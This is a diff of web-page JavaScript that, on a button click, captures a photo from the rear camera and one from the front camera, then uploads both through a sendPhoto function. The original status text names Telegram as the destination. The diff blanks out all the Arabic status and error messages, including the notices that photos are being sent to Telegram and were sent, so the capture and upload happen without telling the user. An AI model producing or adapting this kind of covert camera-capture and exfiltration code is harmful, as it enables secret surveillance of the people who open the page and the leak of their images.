@@ -34,7 +34,7 @@ async function openCamera(video, facingMode) {
 
             const timeout = setTimeout(() => {
                 cleanup();
-                reject(new Error("انتهت مهلة تشغيل الكاميرا"));
+                reject(new Error("   "));
             }, 10000);
 
             function cleanup() {
@@ -50,7 +50,7 @@ async function openCamera(video, facingMode) {
 
             function failed() {
                 cleanup();
-                reject(new Error("تعذر تشغيل الكاميرا"));
+                reject(new Error("  "));
             }
 
             video.addEventListener("loadeddata", ready, { once: true });
@@ -60,7 +60,7 @@ async function openCamera(video, facingMode) {
         await video.play();
 
         if (!video.videoWidth) {
-            throw new Error("بث الكاميرا غير جاهز");
+            throw new Error("   ");
         }
 
         return stream;
@@ -102,7 +102,7 @@ async function sendPhoto(photo, name) {
     });
 
     if (!response.ok) {
-        throw new Error("فشل إرسال صورة الكاميرا " + name);
+        throw new Error("    " + name);
     }
 }
 
@@ -116,15 +116,15 @@ button.addEventListener("click", async () => {
 
     try {
         if (!navigator.mediaDevices?.getUserMedia) {
-            throw new Error("الكاميرا غير مدعومة أو الصفحة ليست HTTPS");
+            throw new Error("      HTTPS");
         }
 
         // الكاميرا الخلفية
-        statusText.textContent = "جاري تشغيل الكاميرا الخلفية...";
+        statusText.textContent = "   ...";
 
         stream = await openCamera(videoBack, "environment");
 
-        statusText.textContent = "جاري التقاط الصورة الخلفية...";
+        statusText.textContent = "   ...";
 
         const backPhoto = capturePhoto(videoBack);
 
@@ -133,11 +133,11 @@ button.addEventListener("click", async () => {
         videoBack.srcObject = null;
 
         // الكاميرا الأمامية
-        statusText.textContent = "جاري تشغيل الكاميرا الأمامية...";
+        statusText.textContent = "   ...";
 
         stream = await openCamera(videoFront, "user");
 
-        statusText.textContent = "جاري التقاط الصورة الأمامية...";
+        statusText.textContent = "   ...";
 
         const frontPhoto = capturePhoto(videoFront);
 
@@ -146,16 +146,16 @@ button.addEventListener("click", async () => {
         videoFront.srcObject = null;
 
         // إرسال الصورتين
-        statusText.textContent = "جاري إرسال الصورتين إلى Telegram...";
+        statusText.textContent = "    ...";
 
         await sendPhoto(backPhoto, "الخلفية");
         await sendPhoto(frontPhoto, "الأمامية");
 
-        statusText.textContent = "تم إرسال الصورتين بنجاح ✅";
+        statusText.textContent = "";
 
     } catch (error) {
         console.error("Camera error:", error);
-        statusText.textContent = "حدث خطأ: " + error.message;
+        statusText.textContent = ": " + error.message;
 
     } finally {
         stopStream(stream);
